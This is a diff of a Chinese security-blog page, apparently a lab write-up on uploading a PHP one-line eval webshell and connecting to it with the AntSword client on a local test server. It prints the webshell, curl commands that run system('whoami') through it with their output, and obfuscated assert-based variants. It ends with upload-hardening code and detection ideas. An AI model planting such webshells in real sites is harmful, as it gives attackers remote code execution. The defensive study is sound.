@@ -4,7 +4,7 @@
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <title>一句话木马和蚁剑：拿到上传点之后怎么把权限稳住 | PHANTOM 怪盗日志</title>
-<meta name="description" content="文件上传能打通只是第一步，真正好用的是把上传点换成一句话木马，再用蚁剑接上去。这篇记一遍完整流程，顺便说清楚它为什么能工作、以及防守方该堵哪里。">
+<meta name="description" content="上传点打通只是第一步，把 payload 换成一句话木马再用蚁剑接上去，才算真正拿到这个目录的读写和执行。这篇记一遍完整流程，也说清楚它为什么防不住。">
 <meta name="author" content="Phantom">
 <meta name="color-scheme" content="dark light">
 <meta name="theme-color" content="#0B0B0D" media="(prefers-color-scheme: dark)">
@@ -15,7 +15,7 @@
 <meta property="og:site_name" content="PHANTOM 怪盗日志">
 <meta property="og:locale" content="zh_CN">
 <meta property="og:title" content="一句话木马和蚁剑：拿到上传点之后怎么把权限稳住 | PHANTOM 怪盗日志">
-<meta property="og:description" content="文件上传能打通只是第一步，真正好用的是把上传点换成一句话木马，再用蚁剑接上去。这篇记一遍完整流程，顺便说清楚它为什么能工作、以及防守方该堵哪里。">
+<meta property="og:description" content="上传点打通只是第一步，把 payload 换成一句话木马再用蚁剑接上去，才算真正拿到这个目录的读写和执行。这篇记一遍完整流程，也说清楚它为什么防不住。">
 <meta property="og:url" content="https://phantom726.github.io/posts/2026-11-26-webshell-antsword.html">
 <meta property="og:image" content="https://phantom726.github.io/assets/img/og.png">
 <meta property="og:image:width" content="1200">
@@ -23,10 +23,10 @@
 <meta property="og:image:alt" content="PHANTOM 怪盗日志">
 <meta name="twitter:card" content="summary_large_image">
 <meta name="twitter:title" content="一句话木马和蚁剑：拿到上传点之后怎么把权限稳住 | PHANTOM 怪盗日志">
-<meta name="twitter:description" content="文件上传能打通只是第一步，真正好用的是把上传点换成一句话木马，再用蚁剑接上去。这篇记一遍完整流程，顺便说清楚它为什么能工作、以及防守方该堵哪里。">
+<meta name="twitter:description" content="上传点打通只是第一步，把 payload 换成一句话木马再用蚁剑接上去，才算真正拿到这个目录的读写和执行。这篇记一遍完整流程，也说清楚它为什么防不住。">
 <meta name="twitter:image" content="https://phantom726.github.io/assets/img/og.png">
 <meta property="article:published_time" content="2026-11-26T00:00:00+08:00">
-<meta property="article:modified_time" content="2026-11-26T00:00:00+08:00">
+<meta property="article:modified_time" content="2026-12-02T00:00:00+08:00">
 <meta property="article:section" content="渗透测试">
 <meta property="article:tag" content="一句话木马">
 <meta property="article:tag" content="蚁剑">
@@ -81,10 +81,10 @@
       "@id": "https://phantom726.github.io/posts/2026-11-26-webshell-antsword.html#post",
       "headline": "一句话木马和蚁剑：拿到上传点之后怎么把权限稳住",
       "name": "一句话木马和蚁剑：拿到上传点之后怎么把权限稳住",
-      "description": "文件上传能打通只是第一步，真正好用的是把上传点换成一句话木马，再用蚁剑接上去。这篇记一遍完整流程，顺便说清楚它为什么能工作、以及防守方该堵哪里。",
+      "description": "上传点打通只是第一步，把 payload 换成一句话木马再用蚁剑接上去，才算真正拿到这个目录的读写和执行。这篇记一遍完整流程，也说清楚它为什么防不住。",
       "inLanguage": "zh-CN",
       "datePublished": "2026-11-26",
-      "dateModified": "2026-11-26",
+      "dateModified": "2026-12-02",
       "url": "https://phantom726.github.io/posts/2026-11-26-webshell-antsword.html",
       "mainEntityOfPage": {
         "@type": "WebPage",
@@ -101,7 +101,7 @@
       },
       "articleSection": "渗透测试",
       "keywords": "一句话木马, 蚁剑, 文件上传, 后渗透",
-      "wordCount": 641,
+      "wordCount": 747,
       "timeRequired": "PT2M",
       "image": "https://phantom726.github.io/assets/img/og.png"
     },
@@ -178,79 +178,80 @@
         <h1 class="post-title">一句话木马和蚁剑：拿到上传点之后怎么把权限稳住</h1>
         <div class="post-meta">
           <time datetime="2026-11-26">DATE&nbsp;<b>2026-11-26</b></time>
-          
-          <span>641 字 · 约 2 分钟读完</span>
+          <span>UPDATED&nbsp;<b>2026-12-02</b></span>
+          <span>747 字 · 约 2 分钟读完</span>
           <span>FILE&nbsp;<b>2026-11-26-webshell-antsword.md</b></span>
         </div>
       </div>
     </header>
 
     <div class="wrap post-body">
-      <div class="prose"><p>上传点打通之后，如果只是弹个 <code>alert</code>，说明不了太多问题。把 payload 换成一句话木马，再用客户端接上去，才叫真正拿到了这个目录的读写和执行。</p>
-<h2 id="一一句话木马长什么样">一、一句话木马长什么样<a class="h-anchor" href="#一一句话木马长什么样" aria-label="复制这一节的链接" data-anchor="一一句话木马长什么样"></a></h2>
-<p>php 的一句话木马核心只有一行：</p>
+      <div class="prose"><p>实验目的：把文件上传点换成一句话木马，用蚁剑连上去，验证拿到的是目标目录的读写和执行权限。</p>
+<p>系统环境：Windows 物理机 + phpStudy（PHP 7.3.4），站点根目录 D:\phpstudy_pro\WWW，用内置服务器起在 8080 端口</p>
+<p>实验工具：curl、蚁剑（AntSword）</p>
+<h2 id="实施细节">实施细节<a class="h-anchor" href="#实施细节" aria-label="复制这一节的链接" data-anchor="实施细节"></a></h2>
+<p>1、先在站点根目录写一个 shell.php。</p>
 <div class="code" data-lang="PHP" data-lines="1">
 <div class="code__bar"><span class="code__lang">PHP</span><span class="code__lines">1 行</span></div>
 <pre><code class="hljs language-php"><span class="hljs-meta">&lt;?php</span> @<span class="hljs-keyword">eval</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">&quot;pass&quot;</span>]); <span class="hljs-meta">?&gt;</span></code></pre></div>
-<p>拆开看三个部分：<code>$_POST[&quot;pass&quot;]</code> 接收名为 <code>pass</code> 的参数，<code>eval</code> 把参数内容当 PHP 代码执行，<code>@</code> 压掉报错。所以发一个 POST，<code>pass</code> 里写什么，服务器就执行什么。</p>
-<p>它小到可以塞进图片的注释段、塞进 <code>Content-Type</code> 伪装过的文件里，这就是它流行的原因。</p>
-<h2 id="二先手动验证它能不能跑">二、先手动验证它能不能跑<a class="h-anchor" href="#二先手动验证它能不能跑" aria-label="复制这一节的链接" data-anchor="二先手动验证它能不能跑"></a></h2>
-<p>别急着开客户端，先用 curl 确认木马活着。写成 <code>php -S</code> 起的站点根目录下的 <code>shell.php</code>：</p>
+<p>2、拆开看这三部分。$_POST[&quot;pass&quot;] 接收名为 pass 的参数，eval 把参数内容当 PHP 代码执行，@ 压掉报错。所以发什么代码，服务器就执行什么。它小到能塞进图片注释段、能塞进伪装过 Content-Type 的文件里，这就是它流行的原因。</p>
+<p>3、起站点，先用 curl 确认木马活着，别急着开客户端。</p>
+<div class="code" data-lang="BASH" data-lines="1">
+<div class="code__bar"><span class="code__lang">BASH</span><span class="code__lines">1 行</span></div>
+<pre><code class="hljs language-bash">php -S 0.0.0.0:8080 -t D:\phpstudy_pro\WWW</code></pre></div>
 <div class="code" data-lang="BASH" data-lines="1">
 <div class="code__bar"><span class="code__lang">BASH</span><span class="code__lines">1 行</span></div>
 <pre><code class="hljs language-bash">curl -s -X POST --data <span class="hljs-string">&quot;pass=echo 7*7;&quot;</span> http://127.0.0.1:8080/shell.php</code></pre></div>
-<p>返回 <code>49</code>，说明 PHP 代码被解析执行了。再要一个身份：</p>
+<p>输出：</p>
+<div class="code" data-lang="TEXT" data-lines="1">
+<div class="code__bar"><span class="code__lang">TEXT</span><span class="code__lines">1 行</span></div>
+<pre><code class="hljs language-text">49</code></pre></div>
+<p>4、再要一个身份。</p>
 <div class="code" data-lang="BASH" data-lines="1">
 <div class="code__bar"><span class="code__lang">BASH</span><span class="code__lines">1 行</span></div>
 <pre><code class="hljs language-bash">curl -s -X POST --data <span class="hljs-string">&quot;pass=system(&#x27;whoami&#x27;);&quot;</span> http://127.0.0.1:8080/shell.php</code></pre></div>
-<p>返回 <code>phantom\phantom</code>，即 Web 服务的运行账号。到这一步，后面所有操作都是锦上添花。</p>
-<h2 id="三用蚁剑接上去">三、用蚁剑接上去<a class="h-anchor" href="#三用蚁剑接上去" aria-label="复制这一节的链接" data-anchor="三用蚁剑接上去"></a></h2>
-<p>蚁剑（AntSword）是个图形化的 webshell 客户端，把「发 POST、取回显、解析成文件列表」这套活封装成了界面。填 URL、填参数名 <code>pass</code>、编码器选默认，双击就连上了。</p>
+<p>输出：</p>
+<div class="code" data-lang="TEXT" data-lines="1">
+<div class="code__bar"><span class="code__lang">TEXT</span><span class="code__lines">1 行</span></div>
+<pre><code class="hljs language-text">phantom\phantom</code></pre></div>
+<p>分析：这是 PHP 进程的运行账号。到这里命令执行已经确认，后面接客户端只是把操作做得更顺手。</p>
+<p>5、打开蚁剑连上去。URL 填 <code>http://127.0.0.1:8080/shell.php</code>，密码填 pass，编码器用默认，双击连接。</p>
 <p><img src="../assets/img/lab/antsword-filemanager.png" alt=""></p>
-<p>左侧是目录树，右侧是文件列表，路径框里能直接跳转。上面这一屏就是连上 <code>shell.php</code> 之后看到的目标目录，<code>shell.php</code> 自己也在列表里。</p>
-<p>能做的操作都在右键菜单里：下载、上传、编辑、改权限、改时间戳，还有「在此处打开终端」——那是把命令执行包成了 cmd 的样子，<code>whoami</code>、<code>ipconfig</code> 都能直接敲。</p>
-<h2 id="四它为什么防不住">四、它为什么防不住<a class="h-anchor" href="#四它为什么防不住" aria-label="复制这一节的链接" data-anchor="四它为什么防不住"></a></h2>
-<p>三个原因叠在一起：</p>
-<ol>
-<li>上传点只看 <code>Content-Type</code> 或者只看扩展名，改个字段就绕过去了；</li>
-<li>上传目录允许解析 PHP，文件落进去就是一个可执行的入口；</li>
-<li>文件名可控，攻击者想叫 <code>shell.php</code> 就叫 <code>shell.php</code>，不用猜路径。</li>
-</ol>
-<h2 id="五防守方该改哪里">五、防守方该改哪里<a class="h-anchor" href="#五防守方该改哪里" aria-label="复制这一节的链接" data-anchor="五防守方该改哪里"></a></h2>
-<p>按性价比排：</p>
-<div class="code" data-lang="PHP" data-lines="10">
-<div class="code__bar"><span class="code__lang">PHP</span><span class="code__lines">10 行</span></div>
-<pre><code class="hljs language-php"><span class="hljs-comment">// 1. 扩展名白名单，不信 Content-Type</span>
-<span class="hljs-variable">$allow</span> = [<span class="hljs-string">&#x27;jpg&#x27;</span>, <span class="hljs-string">&#x27;png&#x27;</span>, <span class="hljs-string">&#x27;gif&#x27;</span>];
+<p>6、连接成功后的界面。左侧是目录树，右侧是文件列表，上方路径框能直接跳转。列表里能看到 shell.php 自己，说明连的就是这个站点目录。</p>
+<p>7、右键菜单里能做的事：下载、上传、编辑、改权限、改时间戳，还有「在此处打开终端」。终端本质是把命令执行包成了 cmd 的样子，whoami、ipconfig 都能直接敲。</p>
+<p>8、为什么这条路走得通。三个条件叠在一起：上传点只看 Content-Type 或只看扩展名，改个字段就绕过去；上传目录允许解析 PHP，文件落进去就是入口；文件名可控，想叫 shell.php 就叫 shell.php，连路径都不用猜。</p>
+<p>9、防守方改哪里。按性价比排，先挡扩展名。</p>
+<div class="code" data-lang="PHP" data-lines="3">
+<div class="code__bar"><span class="code__lang">PHP</span><span class="code__lines">3 行</span></div>
+<pre><code class="hljs language-php"><span class="hljs-variable">$allow</span> = [<span class="hljs-string">&#x27;jpg&#x27;</span>, <span class="hljs-string">&#x27;png&#x27;</span>, <span class="hljs-string">&#x27;gif&#x27;</span>];
 <span class="hljs-variable">$ext</span> = <span class="hljs-title function_ invoke__">strtolower</span>(<span class="hljs-title function_ invoke__">pathinfo</span>(<span class="hljs-variable">$_FILES</span>[<span class="hljs-string">&#x27;f&#x27;</span>][<span class="hljs-string">&#x27;name&#x27;</span>], PATHINFO_EXTENSION));
-<span class="hljs-keyword">if</span> (!<span class="hljs-title function_ invoke__">in_array</span>(<span class="hljs-variable">$ext</span>, <span class="hljs-variable">$allow</span>, <span class="hljs-literal">true</span>)) { <span class="hljs-keyword">exit</span>(<span class="hljs-string">&#x27;bad type&#x27;</span>); }
-
-<span class="hljs-comment">// 2. 重命名，别让攻击者决定文件名</span>
-<span class="hljs-variable">$name</span> = <span class="hljs-title function_ invoke__">bin2hex</span>(<span class="hljs-title function_ invoke__">random_bytes</span>(<span class="hljs-number">8</span>)) . <span class="hljs-string">&#x27;.&#x27;</span> . <span class="hljs-variable">$ext</span>;
-
-<span class="hljs-comment">// 3. 落盘目录禁止执行（nginx）</span>
-<span class="hljs-comment">// location ^~ /uploads/ { location ~ \.php$ { deny all; } }</span></code></pre></div>
-<p>再加一条：<code>disable_functions</code> 里把 <code>system</code>、<code>exec</code>、<code>passthru</code>、<code>eval</code> 相关的都关掉（<code>eval</code> 不是函数关不掉，得靠 <code>disable_classes</code> 和 open_basedir）。真要做到「一句话木马进来也跑不动」，靠的是 <code>open_basedir</code> 限制目录 + 上传目录不可执行，而不是查关键字。</p>
-<h2 id="六顺手记一条检测思路">六、顺手记一条检测思路<a class="h-anchor" href="#六顺手记一条检测思路" aria-label="复制这一节的链接" data-anchor="六顺手记一条检测思路"></a></h2>
-<p>防守方查 webshell，别只查 <code>eval($_POST</code>。一句话木马可以变形：</p>
-<div class="code" data-lang="PHP" data-lines="2">
-<div class="code__bar"><span class="code__lang">PHP</span><span class="code__lines">2 行</span></div>
-<pre><code class="hljs language-php"><span class="hljs-meta">&lt;?php</span> <span class="hljs-variable">$a</span> = <span class="hljs-string">&quot;ass&quot;</span>; <span class="hljs-variable">$b</span> = <span class="hljs-string">&quot;ert&quot;</span>; @<span class="hljs-variable">$a</span>(<span class="hljs-variable">$b</span>)(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">&#x27;x&#x27;</span>]); <span class="hljs-meta">?&gt;</span>
-<span class="hljs-meta">&lt;?php</span> <span class="hljs-title function_ invoke__">call_user_func</span>(<span class="hljs-string">&#x27;assert&#x27;</span>, <span class="hljs-variable">$_POST</span>[<span class="hljs-string">&#x27;x&#x27;</span>]); <span class="hljs-meta">?&gt;</span></code></pre></div>
-<p>所以规则要盯的是行为：<code>$_POST</code> 的值进入了执行类函数、上传目录里出现了 PHP 文件、同一个 IP 对同一个 PHP 文件高频 POST 且参数名固定。这三条比特征码稳。</p>
+<span class="hljs-keyword">if</span> (!<span class="hljs-title function_ invoke__">in_array</span>(<span class="hljs-variable">$ext</span>, <span class="hljs-variable">$allow</span>, <span class="hljs-literal">true</span>)) { <span class="hljs-keyword">exit</span>(<span class="hljs-string">&#x27;bad type&#x27;</span>); }</code></pre></div>
+<p>10、再让攻击者决定不了文件名。</p>
+<div class="code" data-lang="PHP" data-lines="1">
+<div class="code__bar"><span class="code__lang">PHP</span><span class="code__lines">1 行</span></div>
+<pre><code class="hljs language-php"><span class="hljs-variable">$name</span> = <span class="hljs-title function_ invoke__">bin2hex</span>(<span class="hljs-title function_ invoke__">random_bytes</span>(<span class="hljs-number">8</span>)) . <span class="hljs-string">&#x27;.&#x27;</span> . <span class="hljs-variable">$ext</span>;</code></pre></div>
+<p>11、最后把上传目录的执行能力关掉。</p>
+<div class="code" data-lang="TEXT" data-lines="1">
+<div class="code__bar"><span class="code__lang">TEXT</span><span class="code__lines">1 行</span></div>
+<pre><code class="hljs language-text">location ^~ /uploads/ { location ~ \.php$ { deny all; } }</code></pre></div>
+<p>12、再加一层兜底。disable_functions 关掉 system、exec、passthru 这类函数，open_basedir 限制目录。eval 不是函数关不掉，所以真正管用的是上传目录不可执行这一条，查关键字靠不住。</p>
+<p>13、顺手记一条检测思路。一句话木马能变形，比如 $a($b)($_POST[&#39;x&#39;]) 这种拼接、call_user_func(&#39;assert&#39;, ...) 这种回调。所以规则要盯行为：POST 的值进了执行类函数、上传目录里出现 PHP 文件、同一个 IP 对同一个 PHP 文件高频 POST 且参数名固定。</p>
+<h2 id="实验小结">实验小结<a class="h-anchor" href="#实验小结" aria-label="复制这一节的链接" data-anchor="实验小结"></a></h2>
+<p>一句话木马本身没什么技术含量，一行 PHP 而已。它能成事，是因为它前面那些环节都没做：上传点没校验、目录能执行、文件名随便起。</p>
+<p>所以修的时候不要盯着这一行代码改，回头看上传接口和 Web 服务器的配置。防守的落点在配置，不在特征码。</p>
 </div>
-      <aside class="toc" id="toc" aria-label="文章目录"><div class="toc__bar"><span>CONTENTS</span><i id="tocPct">0%</i></div><div class="toc__track"><div class="toc__fill" id="tocFill"></div></div><ul class="toc__list"><li class="lv2"><a href="#一一句话木马长什么样" data-t="一一句话木马长什么样">一、一句话木马长什么样</a></li><li class="lv2"><a href="#二先手动验证它能不能跑" data-t="二先手动验证它能不能跑">二、先手动验证它能不能跑</a></li><li class="lv2"><a href="#三用蚁剑接上去" data-t="三用蚁剑接上去">三、用蚁剑接上去</a></li><li class="lv2"><a href="#四它为什么防不住" data-t="四它为什么防不住">四、它为什么防不住</a></li><li class="lv2"><a href="#五防守方该改哪里" data-t="五防守方该改哪里">五、防守方该改哪里</a></li><li class="lv2"><a href="#六顺手记一条检测思路" data-t="六顺手记一条检测思路">六、顺手记一条检测思路</a></li></ul></aside>
+      <aside class="toc" id="toc" aria-label="文章目录"><div class="toc__bar"><span>CONTENTS</span><i id="tocPct">0%</i></div><div class="toc__track"><div class="toc__fill" id="tocFill"></div></div><ul class="toc__list"><li class="lv2"><a href="#实施细节" data-t="实施细节">实施细节</a></li><li class="lv2"><a href="#实验小结" data-t="实验小结">实验小结</a></li></ul></aside>
     </div>
   </article>
 
   <div class="wrap">
     <div class="post-foot">
       <div class="post-foot__tags"><span class="tag"><span>#一句话木马</span></span><span class="tag"><span>#蚁剑</span></span><span class="tag"><span>#文件上传</span></span><span class="tag"><span>#后渗透</span></span></div>
-      <nav class="pager" aria-label="上下篇"><a class="is-prev" href="2026-11-27-curl-basics.html"><span class="pager__dir">← NEWER</span><span class="pager__t">curl 常用姿势：我平时真会敲的那几条</span></a><a class="is-next" href="2026-11-25-pikachu-walkthrough.html"><span class="pager__dir">OLDER →</span><span class="pager__t">皮卡丘靶场：十二个漏洞的成因、复现和改法</span></a></nav>
+      <nav class="pager" aria-label="上下篇"><a class="is-prev" href="2026-11-27-curl-basics.html"><span class="pager__dir">← NEWER</span><span class="pager__t">curl 常用姿势：我平时真会敲的那几条</span></a><a class="is-next" href="2026-11-25-pikachu-walkthrough.html"><span class="pager__dir">OLDER →</span><span class="pager__t">皮卡丘靶场通关记录：十二个页面，十二行坏代码</span></a></nav>
     </div>
   </div>
 
-  <section class="related"><div class="wrap"><h2 class="related__t">RELATED <i>相关阅读</i></h2><div class="related__grid"><a class="related__item" href="2026-11-25-pikachu-walkthrough.html"><span class="related__cat">渗透测试</span><span class="related__title">皮卡丘靶场：十二个漏洞的成因、复现和改法</span><span class="related__meta">2026.11.25 · 3 min</span></a><a class="related__item" href="2026-12-01-kali-74-mysql-attack.html"><span class="related__cat">渗透测试</span><span class="related__title">课本 7.4：用 Metasploit 打应用服务，我在 Metasploitable2 上重走了一遍</span><span class="related__meta">2026.12.01 · 2 min</span></a><a class="related__item" href="2026-11-29-vsftpd-smiley.html"><span class="related__cat">渗透测试</span><span class="related__title">笑脸漏洞：vsftpd 2.3.4 里那个真的后门</span><span class="related__meta">2026.11.29 · 2 min</span></a></div></div></section>
+  <section class="related"><div class="wrap"><h2 class="related__t">RELATED <i>相关阅读</i></h2><div class="related__grid"><a class="related__item" href="2026-11-25-pikachu-walkthrough.html"><span class="related__cat">渗透测试</span><span class="related__title">皮卡丘靶场通关记录：十二个页面，十二行坏代码</span><span class="related__meta">2026.11.25 · 3 min</span></a><a class="related__item" href="2026-12-01-kali-74-mysql-attack.html"><span class="related__cat">渗透测试</span><span class="related__title">课本 7.4：用 Metasploit 打应用服务，我在 Metasploitable2 上重走了一遍</span><span class="related__meta">2026.12.01 · 3 min</span></a><a class="related__item" href="2026-11-29-vsftpd-smiley.html"><span class="related__cat">渗透测试</span><span class="related__title">笑脸漏洞：vsftpd 2.3.4 里那个真的后门</span><span class="related__meta">2026.11.29 · 2 min</span></a></div></div></section>
 
 </main>
 
